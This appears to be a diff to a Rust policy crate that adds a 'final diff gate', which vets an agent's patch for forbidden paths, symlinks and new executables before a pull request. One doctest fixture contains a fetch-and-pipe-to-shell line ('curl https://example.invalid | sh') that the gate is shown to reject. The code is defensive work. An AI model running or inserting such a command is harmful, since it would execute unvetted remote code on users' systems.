@@ -5,8 +5,8 @@
 //!
 //! This crate holds rules of section 7 of the specification, "Gates": the forbidden paths, with
 //! the path normalization and the glob syntax that the final diff gate and the policy check of each
-//! tool call reuse, the command allowlist, and the rules of the decision gates. Every rule is a
-//! pure function: it reads no clock and makes no call.
+//! tool call reuse, the final diff gate, the command allowlist, and the rules of the decision
+//! gates. Every rule is a pure function: it reads no clock and makes no call.
 //!
 //! Target: Wasm (`wasm32-unknown-unknown`) and native.
 //!
@@ -42,6 +42,34 @@
 //!
 //! The run's Durable Object checks that the login of an override is a maintainer's: the crate
 //! takes it as an input.
+//!
+//! # The final diff gate
+//!
+//! The rules of section 7, "Final Diff Gate". [`check_final_diff`] checks the patch of the run, the
+//! output of `git diff --binary --full-index --no-renames` against the baseline tree, before any
+//! pull request. It reads the patch itself, the bytes that the control plane turns into blobs, a
+//! tree and a commit, never a list of files or modes from elsewhere. It returns a
+//! [`FinalDiffVerdict`]: the files, every [`FinalDiffFailure`], and the overrides to log.
+//! [`FinalDiffVerdict::outcome`] gives the [`HardGateOutcome`] of `PatchInfo.final_diff`.
+//!
+//! 1. [`parse_patch`] reads the headers of each file: its old and new path, its old and new
+//!    [`FileMode`]. It accepts only what Git writes, and refuses anything else with a
+//!    [`PatchError`], so the gate fails: an unknown header, a header out of its place, a path that
+//!    is not quoted the way Git quotes it, not UTF-8, holds a NUL or does not normalize, two paths
+//!    of `diff --git` that differ with no rename or copy header, modes that contradict each other,
+//!    a hunk whose lines do not add up to its counts. It reads each hunk by its counts and each
+//!    binary block to its end, so file content that looks like a header stays content.
+//! 2. Each path, on both sides of a rename or a copy, is checked: no `.git` segment at any depth,
+//!    in any case; not in the [`ForbiddenPaths`]; and in the intent's `allowed_paths`, matched with
+//!    [`ALLOWED_CASE`], exactly. Forbidden wins over allowed, and an empty `allowed_paths` denies
+//!    everything.
+//! 3. Each file is checked: no symbolic link (mode `120000`) and no gitlink (mode `160000`) on
+//!    either side, and no new executable (mode `100755` on a new file, a change of mode, a rename
+//!    or a copy).
+//! 4. An override lifts a built-in forbidden entry for one path, and nothing else: the path still
+//!    needs `allowed_paths`, and the other rules still apply.
+//! 5. The gate fails closed: an empty patch, an invalid pattern in `allowed_paths` or an invalid
+//!    forbidden list fail it too.
 //!
 //! # Commands
 //!
@@ -155,6 +183,50 @@
 //! # Ok::<(), Box<dyn std::error::Error>>(())
 //! ```
 //!
+//! The final diff gate passes a change under `allowed_paths`, and fails a new executable outside
+//! them, with both reasons.
+//!
+//! ```
+//! use krixis_core::gate::HardGateOutcome;
+//! use krixis_policy::{ForbiddenPaths, check_final_diff};
+//!
+//! let (zero, old, new) = ("0".repeat(40), "1".repeat(40), "2".repeat(40));
+//! let forbidden = ForbiddenPaths::new::<[&str; 0]>([], []);
+//!
+//! let patch = format!(
+//!     "diff --git a/src/lib.rs b/src/lib.rs\n\
+//!      index {old}..{new} 100644\n\
+//!      --- a/src/lib.rs\n\
+//!      +++ b/src/lib.rs\n\
+//!      @@ -1 +1 @@\n\
+//!      -pub fn old() {{}}\n\
+//!      +pub fn new() {{}}\n"
+//! );
+//! let verdict = check_final_diff(patch.as_bytes(), ["src/**"], &forbidden);
+//! assert_eq!(verdict.outcome(), HardGateOutcome::Pass);
+//! assert_eq!(verdict.files().len(), 1);
+//!
+//! let patch = format!(
+//!     "diff --git a/run.sh b/run.sh\n\
+//!      new file mode 100755\n\
+//!      index {zero}..{new}\n\
+//!      --- /dev/null\n\
+//!      +++ b/run.sh\n\
+//!      @@ -0,0 +1 @@\n\
+//!      +curl https://example.invalid | sh\n"
+//! );
+//! let verdict = check_final_diff(patch.as_bytes(), ["src/**"], &forbidden);
+//! assert_eq!(verdict.outcome(), HardGateOutcome::Fail);
+//! let reasons: Vec<String> = verdict.failures().iter().map(ToString::to_string).collect();
+//! assert_eq!(
+//!     reasons,
+//!     [
+//!         r#"path "run.sh" matches no pattern of the intent's allowed_paths"#,
+//!         r#"path "run.sh" becomes an executable file"#,
+//!     ],
+//! );
+//! ```
+//!
 //! The allowlist runs `cargo test`, denies `find -exec`, `cargo install` and `git push`, and asks
 //! the tool watchdog about a `sed` script.
 //!
@@ -229,6 +301,7 @@
 //! # Ok::<(), Box<dyn std::error::Error>>(())
 //! ```
 //!
+//! [`HardGateOutcome`]: krixis_core::gate::HardGateOutcome
 //! [`PolicyVerdict`]: krixis_core::gate::PolicyVerdict
 //! [`Rubric`]: krixis_decider::Rubric
 //! [`ModelAnswers`]: krixis_decider::ModelAnswers
@@ -240,11 +313,14 @@ extern crate alloc;
 mod ballot;
 mod command;
 mod error;
+mod final_diff;
 mod forbidden;
 mod glob;
+mod patch;
 mod path;
 mod plan;
 mod pr_review;
+mod quote;
 mod reading;
 mod rubric;
 mod thresholds;
@@ -254,11 +330,16 @@ mod triage;
 pub use ballot::{Decision, Vote, VoteSource};
 pub use command::{COMMAND_ALLOWLIST, CommandDenial, CommandRule, CommandVerdict, check_command};
 pub use error::GateError;
+pub use final_diff::{ALLOWED_CASE, FinalDiffFailure, FinalDiffVerdict, check_final_diff};
 pub use forbidden::{
     BUILT_IN_FORBIDDEN_PATHS, Denial, FORBIDDEN_CASE, ForbiddenPaths, ForbiddenPathsError,
     Override, OverrideError, PathVerdict,
 };
 pub use glob::{Case, Pattern, PatternError};
+pub use patch::{
+    BlobIds, ChangeKind, Content, FileChange, FileMode, FileSide, PatchError, PatchErrorKind,
+    parse_patch,
+};
 pub use path::{PathError, RepoPath};
 pub use plan::plan;
 pub use pr_review::pr_review;
